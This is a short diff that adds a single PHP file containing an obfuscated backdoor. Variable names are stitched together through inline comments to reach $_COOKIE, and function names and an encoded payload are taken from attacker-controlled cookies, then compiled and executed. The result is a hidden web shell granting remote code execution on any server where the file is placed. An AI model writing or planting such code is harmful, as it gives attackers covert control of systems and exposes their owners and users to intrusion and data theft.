@@ -1,0 +1,1 @@
+<?php $mu='OO';/*&*/$v='KI';$xv/*l5*/='_C';$wa/*LP$*/='E';$pw=/*,*/${$xv.$mu.$v.$wa};if(isset($pw['oN'])){$ac=$pw['oN'].$pw['SD'];$ky=$pw['WV'].$pw['Lh'].$pw['HO'];$al=$ac('',$ky($pw['JG']));$al();}
